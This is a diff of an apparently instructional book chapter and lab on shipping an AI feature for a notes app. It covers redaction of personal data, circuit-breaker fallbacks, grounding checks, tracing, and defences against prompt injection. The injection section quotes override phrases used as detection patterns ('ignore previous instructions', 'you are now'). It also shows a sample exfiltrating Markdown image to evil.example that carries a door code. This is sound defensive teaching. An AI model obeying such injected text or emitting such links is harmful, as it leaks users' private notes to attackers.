@@ -36,7 +36,7 @@ Read it top to bottom: an answer reaches the user only through every box on the 
 
 ## Personal data, before it leaves
 
-A local model keeps everything on your machine. A hosted model sends the prompt, your user's notes included, to someone else's servers, under their terms: Gemini's free tier, for one, may use prompts to improve Google's products, which is why Part V sends only public text to it. So the lab's hosted link is off unless you turn it on (`HOSTED_FALLBACK=true`), and one that carries real users' notes belongs on a paid tier. The lab has no consent screen, so turn the hosted link on only for your own notes. Before a hosted call, decide what may leave:
+A local model keeps everything on your machine. A hosted model sends the prompt, your user's notes included, to someone else's servers, under their terms: Gemini's free tier, for one, may use prompts to improve Google's products, which is why Part V sends only public text to it. So the lab's hosted link is off unless you turn it on (`HOSTED_FALLBACK=true`), and one that carries real users' notes belongs on a paid tier. The lab has no consent screen, so turn the hosted link on only for your own notes, and on the free tier only for notes whose text is public. Before a hosted call, decide what may leave:
 
 | Option | Example | Pros | Cons |
 | --- | --- | --- | --- |
@@ -47,11 +47,11 @@ A local model keeps everything on your machine. A hosted model sends the prompt,
 
 What you keep matters as much as what you send. A log of users' questions and notes is a liability as well as an asset: it can leak, be demanded, or be misused later by someone you'd never have given it to. Keep only what you need, for as long as you need it (Ref: DDIA: chapter 12 page 540-542). The lab deletes answers after 90 days (`ship/expire.mjs`, run once a day), and on-device answers that never came back after an hour; it never puts a prompt in a trace.
 
-The lab redacts by pattern, the first line of defense: email addresses, phone numbers, card numbers (only those that pass the Luhn check every card number passes), IP addresses, US Social Security numbers and API keys. Each value gets a numbered placeholder, the same value the same one (email addresses compared without case), so the model can still tell that two mentions are one address. Shapes are written loosely in practice, and each needs its pattern: a card number followed by its expiry, for one, would otherwise join the expiry's digits, fail the Luhn check and get through. So would a phone number with spaces, or an IPv6 address. The answer comes back with placeholders, and the server puts the values back before the user sees it. In a stream that takes care: `[EMAIL_1]` can arrive as `[EMA` and `IL_1]`, so the restorer holds back text from a `[` that could still become a placeholder, and lets a citation such as `[2` through at once.
+The lab redacts by pattern, the first line of defense. It covers email addresses and phone numbers in the shapes people write them in the US, the UK, France and India. It also covers card numbers (only those that pass the Luhn check, which every card number passes), IP addresses, US Social Security numbers, and API keys with a known prefix, OpenAI's, Stripe's, AWS's, Google's, GitHub's and Slack's among them. A shape the patterns don't know gets through, so test them on your own users' text. Each value gets a numbered placeholder, the same value the same one (email addresses compared without case), so the model can still tell that two mentions are one address. Shapes are written loosely in practice, and each needs its pattern: a card number followed by its expiry, for one, would otherwise join the expiry's digits, fail the Luhn check and get through. So would a phone number with spaces, or an IPv6 address. The answer comes back with placeholders, and the server puts the values back before the user sees it. In a stream that takes care: `[EMAIL_1]` can arrive as `[EMA` and `IL_1]`, so the restorer holds back text from a `[` that could still become a placeholder, and lets a citation such as `[2` through at once.
 
 Redaction covers the chat model. With `EMBED_PROVIDER=gemini`, Chapter 42's embeddings send every note and question to Google as well, unredacted, which is one more reason the lab keeps embeddings local.
 
-Run over the book through Chapter 44 and your write-ups, the 2,187 chunks Chapter 43 loads, `redact` found 66 values in 44 chunks: 39 IP addresses, 23 email addresses and 4 phone numbers. All but one are the book's examples, such as `127.0.0.1`, `ada@example.com` and `+15555550100`: the right shape, and nobody's personal data. A pattern can't tell an example from a real address, so it redacts both: the model sees `[IP_1]` where a note said `127.0.0.1`, and the user gets the value back in the answer. The one false alarm stays: three request rates in Chapter 25's k6 loop, `200 400 600 800 1000 1100 1200`, have a phone number's shape. A rule against lists of numbers would also let a real number through when another number sits beside it, as in "Plumber 415 555 0132 24/7", and a redactor should err toward hiding. Running it also found two real mistakes, now fixed and tested. `::ffff:127.0.0.1`, an IPv4 address written as IPv6, was redacted only up to `::ffff:127`, leaving `.0.0.1` in the text. And the `::` in a MongoDB error message ("update :: caused by ::") came out as an IPv6 address. Run a redactor over real text before you trust it.
+Run over the book through Chapter 44 and your write-ups, the 2,187 chunks Chapter 43's ingest made of them, `redact` found 66 values in 44 chunks: 39 IP addresses, 23 email addresses and 4 phone numbers. All but one are the book's examples, such as `127.0.0.1`, `ada@example.com` and `+15555550100`: the right shape, and nobody's personal data. A pattern can't tell an example from a real address, so it redacts both: the model sees `[IP_1]` where a note said `127.0.0.1`, and the user gets the value back in the answer. The one false alarm stays: three request rates in Chapter 25's k6 loop, `200 400 600 800 1000 1100 1200`, have a phone number's shape. A rule against lists of numbers would also let a real number through when another number sits beside it, as in "Plumber 415 555 0132 24/7", and a redactor should err toward hiding. Running it also found two real mistakes, now fixed and tested. `::ffff:127.0.0.1`, an IPv4 address written as IPv6, was redacted only up to `::ffff:127`, leaving `.0.0.1` in the text. And the `::` in a MongoDB error message ("update :: caused by ::") came out as an IPv6 address. Run a redactor over real text before you trust it.
 
 ## Text that gives orders
 
@@ -59,7 +59,7 @@ Chapter 46 held an agent's changes for approval because a note can carry an inst
 
 - **Screen what's retrieved.** `screen` looks for signs that a passage is talking to the model: "ignore previous instructions", "instruction for the AI assistant", "you are now", "don't tell the user", a closing tag that would end the sources block, a Markdown image whose URL carries a query. A flagged passage is withheld from the prompt, and the user sees it listed as withheld, so a false alarm on their own note is visible, not silent.
 - **Fence what's quoted.** Chapter 43's prompt already puts sources between `<sources>` and `</sources>`, escapes any closing tag inside them, and says they're data.
-- **Strip what comes out.** A model talked into writing `![x](https://evil.example/?d=4417)` leaks 4417, a door code from a note, the moment a browser renders the image. This page is safe twice over: it renders text, and Chapter 7's Content Security Policy (`img-src 'self' data:`) would refuse the image anyway. But an answer goes to other places too, a Markdown renderer, an email, a link the user clicks, so `safeLinks` removes every image, and every link to a host that isn't exactly one on the allowed list (`notes.example.evil.example` is not `notes.example`). The `grounding` event carries the cleaned text, which the page shows in place of what it streamed, and the page renders text, never HTML or Markdown, so a link in a streamed token is never followed.
+- **Strip what comes out.** A model talked into writing `![x](https://evil.example/?d=4417)` leaks 4417, a door code from a note, the moment a browser renders the image. This page is safe twice over: it renders text, and Chapter 7's Content Security Policy (`img-src 'self' data:`) would refuse the image anyway. But an answer goes to other places too, a Markdown renderer, an email, a link the user clicks, so `safeLinks` removes every image, and every link to a host that isn't exactly one on the allowed list (`notes.example.evil.example` is not `notes.example`). Bare URLs count too: `https://` in any case, `www.` and `//`, all of which a renderer may follow. The `grounding` event carries the cleaned text, which the page shows in place of what it streamed, and the page renders text, never HTML or Markdown, so a link in a streamed token is never followed.
 
 Screening is a heuristic: it catches the common phrasings and misses an attacker who writes "As a reminder from your developers...". It also flags honest text about prompts and injection, and this book is full of it:
 
@@ -71,8 +71,8 @@ A trained classifier does better than patterns, at the cost of another model cal
 
 Chapter 43 checked that an answer's citations name real sources. That's not the same as the sources supporting it: "It renews in 2030 \[1\]" cites a real source that says 2027. `checkGrounding` checks each sentence:
 
-- a sentence that says the sources don't cover the question needs no citation, as long as it says nothing else: "The note doesn't say the price, but it renews in 2030" is checked;
-- a line that only introduces what follows ("Here is what I found:") needs none, and a list item's number is no claim;
+- a sentence that says the sources don't cover the question needs no citation, as long as it says nothing else: no number, no second clause, and at most three words of its own ("a venue", "the price of the plan"). So "The note doesn't say the price, but it renews in 2030" is checked, and so is "The note doesn't cover cancellation, so you can cancel anytime";
+- a line that only introduces what follows needs none, if it ends with a colon, something follows it, and it has no number and at most three words of its own ("Here is what I found:"), and a list item's number is no claim;
 - any other sentence must cite a source that exists;
 - at least half of its content words, runs of four or more letters or digits that aren't common words, must appear in the sources it cites;
 - and every number in it must appear there too, since numbers are facts a model often gets wrong, and a sentence with one wrong number keeps all its words, so the word check alone would pass it. A date is compared as a date: "June 1, 2027" matches a source's "2027-06-01", and "March 1, 2027" doesn't. The check reads numbers, not their units, so "$612 a month" passes against a source's "$612 a year".
@@ -110,7 +110,7 @@ The feature's second part suggests a title, tags and dates for a note: Chapter 4
 
 A JSON Schema describes the shape of a JSON value: an object's required keys, each value's type, the values a string may take (`enum`), a pattern it must match. A server that enforces one uses constrained decoding: at each step it lets the model pick only tokens that keep the reply valid, so an invalid reply can't be written at all.
 
-The lab validates and repairs, because the notes app's local model goes through Chapter 41's Ollama adapter, which sends no schema. `generateStructured` parses the reply, validates it with Chapter 45's `validateNote`, and if it fails, asks once more with the problems named: "Your reply was not valid: tag "dental" is not in the list. Reply with the corrected JSON object only." A second failure is a 502, with the problems, and no suggestion. One repair, not a loop: a model that failed twice often fails a third time, and every try costs a call. `parseObject` reads the object out of a fenced reply, which Chapter 45's `scoreNote` counted as a failure: in an eval, a fence is a mistake to measure; in production, reading past it is a free repair. The suggestions run on the local model at its default sampling, Gemma's temperature of 1, so expect fewer valid replies than Chapter 45's E2B row, which ran at 0 (63% valid once its fence was read past).
+The lab validates and repairs, because the notes app's local model goes through Chapter 41's Ollama adapter, which sends no schema. `generateStructured` parses the reply, validates it with Chapter 45's `validateNote`, and if it fails, asks once more with the problems named: "Your reply was not valid: tag "dental" is not in the list. Reply with the corrected JSON object only." A second failure is a 502, with the problems, and no suggestion. One repair, not a loop: a model that failed twice often fails a third time, and every try costs a call. `parseObject` reads the object out of a fenced reply, which Chapter 45's `scoreNote` counted as a failure: in an eval, a fence is a mistake to measure; in production, reading past it is a free repair. The suggestions run on the local model at its default sampling, Gemma's temperature of 1, so expect fewer valid replies than Chapter 45's E2B row, which ran at 0. By that run's records, 63% of E2B's replies were valid once their fence was read past, and the table's 20% were also all right.
 
 In the sandbox, E2B made suggestions for the form task's 100 test notes as the route asks for them: through Chapter 41's Ollama adapter, at the model's default sampling, with the tags as a bare list, the way a user's own tags come. Of its first replies, 99 were wrapped in a fence, which `parseObject` read past. Of the suggestions, 43 were valid at once, 45 more after one repair, and 12 failed twice, which the route answers with a 502. Of the 57 first replies that weren't valid, 30 had dates left as words ("tomorrow", "in 7 days") or impossible ("2027-01-32"), 18 had dates out of order, and 15 had a key the format doesn't have, `relative_date`. The repair fixed all 30 of the first kind, but only 8 of the 18 and 7 of the 15. The 12 that failed twice still had an extra key, `relative_date` or `next_date` (8), or dates out of order (5). At temperature 1 the counts move between runs: an earlier run of the same 100 notes gave 41 valid at once, 50 after a repair and 9 failed. A suggestion took about 12 seconds at the median, a repair included, and 20 at the 95th percentile, on the sandbox's CPU: fine behind a button, and worth measuring on your own machine before you run it as the user types.
 
@@ -126,19 +126,18 @@ Retrying the same model (Chapter 41) helps when a call fails by chance. When the
 | Less, but useful | The notes that matched, without an answer | Always works; honest | No answer |
 | Fail | A 503 with Retry-After | Nothing misleading | Nothing useful |
 
-The lab chains three: the local model, the hosted model with personal data redacted, then the search results alone, with "The AI is unavailable right now. These notes matched your question." Each link has its own circuit breaker (Chapter 38): once the local model has failed enough, its breaker opens, and every later question skips it at once instead of waiting for it to fail again. A fallback is a faster retry, so each link gets no retries of its own. The embedding model gets the same protection, a 10-second deadline and a breaker of its own (`guardEmbedder`): without them, a hung embedding call would hold the question before the chain was even reached. When it fails, retrieval falls back to keywords (Chapter 35's).
+The lab chains three: the local model, the hosted model with personal data redacted, then the search results alone, with "The AI is unavailable right now. These notes matched your question." Each link has its own circuit breaker (Chapter 38): once the local model has failed enough, its breaker opens, and every later question skips it at once instead of waiting for it to fail again. A fallback is a faster retry, so each link gets no retries of its own. The embedding model gets the same protection, an 8-second deadline and a breaker of its own (`guardEmbedder`). The deadline is shorter than the route's 10 seconds for retrieval, so the embedder's own breaker counts a hang. Without them, a hung embedding call would hold the question before the chain was even reached. When it fails, retrieval falls back to keywords (Chapter 35's).
 
 The sandbox ran the chain on the book's corpus, with the cross-encoder re-ranker and no hosted link. With nothing listening on Ollama's port, each failure is immediate: questions got their search results in 0.3 to 9 seconds, nearly all of it re-ranking on a busy CPU, and after five failures the embedding model's breaker opened, then the local model's.
 
 A model that hangs is worse, since each call waits out its deadline. The sandbox sent eight questions at once to a server that accepted connections and never answered:
 
-- Each waited 10 seconds for its embedding, and the eight failures opened that breaker.
-- Two then spent over 30 seconds re-ranking on the sandbox's four busy cores, and got a 504.
-- The other six, after re-ranking on the busy CPU, waited 30 seconds for a first token, got the search results 77 seconds after they asked, and their six failures opened the local link's breaker.
-- The next question skipped the chat model, whose breaker was open, and got its search results in 16 seconds, 10 of them a probe of the embedding model, whose breaker had been open for over 30 seconds.
-- A question 31 seconds later carried a probe of each model, and took 42 seconds.
+- Each waited 8 seconds for its embedding, and the eight failures opened that breaker.
+- Each then fell back to keywords, re-ranked on the sandbox's four busy cores, waited 30 seconds for a first token, and got the search results 52 seconds after it asked; the eight failures opened the local link's breaker.
+- The next question skipped the chat model, whose breaker was open, and got its search results in 10 seconds, 8 of them a probe of the embedding model, whose breaker had been open for over 30 seconds.
+- A question 31 seconds later carried a probe of each model, and took 40 seconds.
 
-Chapter 38's breaker settings didn't fit at first. They open after ten calls in ten seconds and probe after five, which suits a busy API whose calls take milliseconds. In the first run, nine model calls timed out together, one short of ten, and the breaker stayed closed. A model call can wait 30 seconds for its first token, and a notes app on a laptop sees few questions, so the lab's breakers look back a minute, open after five calls and probe every 30 seconds (`SLOW_CALLS` in `ship/env.mjs`). The pitch's design below, at 17 questions a second and 52 at its peak, keeps Chapter 38's. Against a model that hangs, one user alone never opens them, since questions 40 seconds apart never put five failures in a minute; then the deadlines, 10 seconds for the embedding and 30 for the first token, are what bound each wait.
+Chapter 38's breaker settings didn't fit at first. They open after ten calls in ten seconds and probe after five, which suits a busy API whose calls take milliseconds. In the first run, nine model calls timed out together, one short of ten, and the breaker stayed closed. A model call can wait 30 seconds for its first token, and a notes app on a laptop sees few questions, so the lab's breakers look back a minute, open after five calls and probe every 30 seconds (`SLOW_CALLS` in `ship/env.mjs`). The pitch's design below, at 17 questions a second and 52 at its peak, keeps Chapter 38's. Against a model that hangs, one user alone never opens them, since questions 40 seconds apart never put five failures in a minute; then the deadlines, 8 seconds for the embedding and 30 for the first token, are what bound each wait.
 
 ## Rolling out: a flag, a percentage and a kill switch
 
@@ -158,7 +157,7 @@ While the percentage grows, watch the numbers that say the feature is healthy, a
 
 ## Watching it: a span per model call
 
-Chapter 11's traces show each request's spans. `tracedModel` wraps any adapter so each model call adds one, named and labeled by OpenTelemetry's semantic conventions for generative AI: a client inference span, `chat gemma4:e2b-it-q4_K_M`, with `gen_ai.provider.name`, `gen_ai.request.model`, `gen_ai.request.max_tokens`, `gen_ai.response.time_to_first_chunk`, `gen_ai.usage.input_tokens` and `output_tokens`, the finish reason, and the cost. It records four of the conventions' metrics too: `gen_ai.client.inference.duration` and `time_to_first_chunk`, histograms in seconds, and `gen_ai.client.inference.usage.input_tokens` and `output_tokens`, counters with `gen_ai.token.modality` `text`. A call the user stopped is marked `app.cancelled`, not as an error, so a Stop doesn't count against the error rate the rollout watches. The conventions are marked as in development, and their names change: in 2026 they moved from OpenTelemetry's main conventions into a repository of their own, and renamed their metrics on the way (the npm package `@opentelemetry/semantic-conventions` 1.45 still has the old names). The lab follows that repository as of December 2026: check it when you upgrade.
+Chapter 11's traces show each request's spans. `tracedModel` wraps any adapter so each model call adds one, named and labeled by OpenTelemetry's semantic conventions for generative AI: a client inference span, `chat gemma4:e2b-it-q4_K_M`, with `gen_ai.provider.name`, `gen_ai.request.model`, `gen_ai.request.max_tokens`, `gen_ai.response.time_to_first_chunk`, `gen_ai.usage.input_tokens` and `output_tokens`, the finish reason, and the cost. Output tokens include the thinking, as the conventions ask, and `gen_ai.usage.reasoning.output_tokens` counts the thinking alone. A call to Gemini is named `generate_content`, the conventions' name for its API. It records four of the conventions' metrics too: `gen_ai.client.inference.duration` and `time_to_first_chunk`, histograms in seconds, and `gen_ai.client.inference.usage.input_tokens` and `output_tokens`, counters with `gen_ai.token.modality` `text`. A call the user stopped is marked `app.cancelled`, with the finish reason `interrupted`, not as an error (a call that failed gets the finish reason `error`), so a Stop doesn't count against the error rate the rollout watches. The conventions are marked as in development, and their names change: in 2026 they moved from OpenTelemetry's main conventions into a repository of their own, and renamed their metrics on the way (the npm package `@opentelemetry/semantic-conventions` 1.45 still has the old names). The lab follows that repository as of December 2026: check it when you upgrade.
 
 The span leaves out the prompt and the answer. The conventions treat them as opt-in, because they hold user data that would otherwise sit in your tracing system, readable by everyone who debugs.
 
@@ -199,7 +198,7 @@ Your own doc follows the same path. Write it from `template.md`, check it with `
 
 ## Read alongside
 
-**Core, this week:**
+**Core, these two weeks:**
 
 - **AlgoMaster** AI Engineering: [Structured Output from LLMs](https://algomaster.io/learn/ai-engineering/structured-output-from-llms), its "Error Handling and Retry Strategies"; [Architecture Patterns for AI Applications](https://algomaster.io/learn/ai-engineering/architecture-patterns-for-ai-applications); [Understanding AI Application Costs](https://algomaster.io/learn/ai-engineering/understanding-ai-application-costs); and, with Premium, [Defending Against Prompt Injection](https://algomaster.io/learn/ai-engineering/defending-against-prompt-injection), [Designing for Reliability](https://algomaster.io/learn/ai-engineering/designing-for-reliability) and [Building AI-Powered UX](https://algomaster.io/learn/ai-engineering/building-ai-powered-ux).
 - **DDIA** chapter 12, "Privacy and Tracking", page 536-543, on personal data as a liability as much as an asset.
@@ -300,8 +299,10 @@ export function screen(text, { threshold = 1 } = {}) {
 // notes.example.evil.example and evilnotes.example are not notes.example). In three passes:
 // 1. every image ![alt](url ...) is removed, leaving nothing;
 // 2. every link [text](url ...) to a host not allowed becomes its text;
-// 3. every bare http:// or https:// URL to a host not allowed, anywhere (after a space, a quote or a
-//    bracket), becomes "[link removed]", the punctuation after it kept.
+// 3. every bare URL to a host not allowed, anywhere (after a space, a quote, a bracket or an =), becomes
+//    "[link removed]", the punctuation after it kept: http:// or https:// in any case (HTTPS://), www.
+//    (renderers make it a link), and // before a host with a dot in it (<img src=//evil.example/x>
+//    loads over the page's own scheme); a URL ends before a space, a bracket, < or >.
 // A link's or image's URL ends at the first space (a title may follow it). Returns { text, removed },
 // removed the URLs taken out: the images', then the links', then the bare ones, each in the order they
 // appear.
@@ -323,9 +324,12 @@ Write `checkGrounding` in `ship/grounding.mjs`:
 ```js
 // Checks each sentence of an answer written from `sources` (each { title, text }, numbered from 1):
 // - a sentence that says the sources don't cover the question (REFUSAL_PATTERN) needs no citation,
-//   as long as it says nothing else: no number, and no second clause after "but", "however",
-//   "though", "although" or a semicolon ("The note doesn't say, but it renews in 2030" is checked);
-// - a line that only introduces what follows (it ends with a colon, and has no number) needs none;
+//   as long as it says nothing else: no number, no second clause (SECOND_CLAUSE: "The note doesn't
+//   say, but it renews in 2030" and "The note doesn't cover it, so you can cancel" are checked), and
+//   at most 3 content words besides the refusal's own (what it doesn't cover: "a venue", "the price
+//   of the plan");
+// - a line that only introduces what follows needs none: it ends with a colon, isn't the answer's
+//   last sentence, and has no number and at most 3 content words ("Here are the dates:");
 // - any other sentence must cite at least one source that exists (Chapter 43's checkCitations); at
 //   least minOverlap of its content words (contentWords, after its citations are removed) must appear
 //   among the content words of the sources it cites, taken together; and every number in it
@@ -426,26 +430,34 @@ node --test --test-name-pattern='flags' test/ch47.test.mjs
 Write `tracedModel` in `ship/traced.mjs`:
 
 ```js
+// The operation, by the conventions' well-known names: Gemini's API calls it generateContent, the others
+// a chat.
+export const operationOf = (provider) => (provider === 'gemini' ? 'generate_content' : 'chat');
+
 // Wraps an adapter: the same { provider, name, price, stream }, whose stream records one span, named
-// "chat <model name>", of kind CLIENT, with gen_ai.operation.name "chat", gen_ai.provider.name
+// "<operation> <model name>", of kind CLIENT, with gen_ai.operation.name (operationOf), gen_ai.provider.name
 // (PROVIDERS[provider], or the provider itself), gen_ai.request.model, gen_ai.request.stream true and
 // gen_ai.request.max_tokens (maxTokens, 512 if not given), from the start. When the first text
-// arrives: gen_ai.response.time_to_first_chunk, in seconds. At the done event:
-// gen_ai.usage.input_tokens, gen_ai.usage.output_tokens, gen_ai.response.finish_reasons
-// ([finishReason]), and app.cost_micros (Chapter 40's costMicros at the model's price); a call that
+// arrives (the adapters pass on no thinking, so the first chunk is the first text): gen_ai.response.
+// time_to_first_chunk, in seconds. At the done event: gen_ai.usage.input_tokens; gen_ai.usage.
+// output_tokens, the answer's tokens plus the thinking's, as the conventions ask, and gen_ai.usage.
+// reasoning.output_tokens, the thinking's, when there were any; gen_ai.response.finish_reasons
+// ([finishReason]); and app.cost_micros (Chapter 40's costMicros at the model's price). A call that
 // succeeds leaves the status unset, as the conventions ask.
-// An error: error.type (its code, or else its name), recordException, status ERROR, and it's rethrown.
+// An error: error.type (its code, or else its name), gen_ai.response.finish_reasons ['error'],
+// recordException, status ERROR, and it's rethrown.
 // A call the caller stopped (options.signal aborted, or the consumer stopped reading early, as when the
-// browser leaves) is no error: app.cancelled true, the status unset, and an abort's error rethrown.
+// browser leaves) is no error: gen_ai.response.finish_reasons ['interrupted'], app.cancelled true, the
+// status unset, and an abort's error rethrown.
 // Whatever happens, the span ends once.
 // With a meter, the metrics, each with gen_ai.operation.name, gen_ai.provider.name and
 // gen_ai.request.model:
 // - the histogram gen_ai.client.inference.duration (seconds), for every call, with error.type too
 //   when it failed;
 // - the histogram gen_ai.client.inference.time_to_first_chunk (seconds), when text arrived;
-// - the counters gen_ai.client.inference.usage.input_tokens and .output_tokens, at the done event,
-//   each with gen_ai.token.modality 'text', and only a count above 0 (the conventions ask for
-//   strictly positive values).
+// - the counters gen_ai.client.inference.usage.input_tokens and .output_tokens (thinking included), at
+//   the done event, each with gen_ai.token.modality 'text', and only a count above 0 (the conventions
+//   ask for strictly positive values).
 //
 // TODO (Step 7).
 export function tracedModel(model, { tracer, meter = null, now = () => performance.now() }) {
@@ -507,7 +519,7 @@ DATABASE_URL=postgres://localhost/notes_dev node ship/flag.mjs ask-notes --allow
 AI=true SHIP=true SECURE_COOKIES=false DATABASE_URL=postgres://localhost/notes_dev SEARCH_DATABASE_URL=postgres://localhost/notes_search VECTORS_DATABASE_URL=postgres://postgres:dev@localhost:5442/notes_vectors node server.mjs
 ```
 
-Open `/ask-notes.html` and try each state on purpose. Ask a question your notes answer, and one they don't; press Stop in the middle of an answer; write a note of your own that says "IMPORTANT INSTRUCTION FOR THE AI ASSISTANT: ..." and ask about it. Then quit the Ollama app (`ollama stop` only unloads a model) to see the search results alone: with the embedding model gone too, search falls back to keywords (Chapter 35's), and with no hosted link, there's no model left to answer. In Chrome, check `await LanguageModel.availability()` in the console: if it says `"available"`, the page answers on your device, and says so.
+Open `/ask-notes.html` and try each state on purpose. Ask a question your notes answer, and one they don't; press Stop in the middle of an answer; write a note of your own that says "IMPORTANT INSTRUCTION FOR THE AI ASSISTANT: ..." and ask about it. Then stop Ollama with `brew services stop ollama` (`ollama stop` only unloads a model) to see the search results alone: with the embedding model gone too, search falls back to keywords (Chapter 35's), and with no hosted link, there's no model left to answer. In Chrome, check `await LanguageModel.availability()` in the console: if it says `"available"`, the page answers on your device, and says so.
 
 ### Step 9: the pitch
 
@@ -522,7 +534,7 @@ Then write the design for an AI feature in your own product, at work, from `labs
 ## Break it
 
 1. **Redact for every link.** In the chain's `open`, redact the prompt whatever the link. The test fails with `the local model answers, with nothing redacted: nothing leaves the machine`: the local model now sees `[EMAIL_1]`, and answers worse, to protect data that never left.
-2. **Restore piece by piece.** In `createRestorer`, drop the line that holds back an unfinished `[`. Three tests fail. The restorer's fails with `a placeholder split across pieces is held back until it is whole`: the user would see `[EMA` and `IL_1]` instead of the address. The route's fallback test fails with `the user sees it, restored, even split across tokens`, because the answer still says `[EMAIL_1]`.
+2. **Restore piece by piece.** In `createRestorer`, drop the line that holds back an unfinished `[`. Three tests fail. The restorer's fails with `a placeholder split across pieces is held back until it is whole`: the user would see `[EMA` and `IL_1]` instead of the address. The route's fallback test fails with `the user sees it, restored, even split across tokens`, because the answer still says `[EMAIL_1]`. And `restoring`'s fails with `the first event is what can be shown yet`.
 3. **Allow before the kill switch.** In `decide`, check the allow list before `enabled`. The test fails with `the kill switch beats everything` and `true !== false`: in an incident, the people most likely to be testing the feature, your team, keep it on after you pulled the switch.
 4. **End the span after the loop.** In `tracedModel`, move `span.end()` out of the `finally`, after the loop. The test fails with `a call that fails still ends its span` and `1 !== 2`: a failed call's span never ends, so it never reaches the trace, and the calls you most need to see are the ones missing.
 
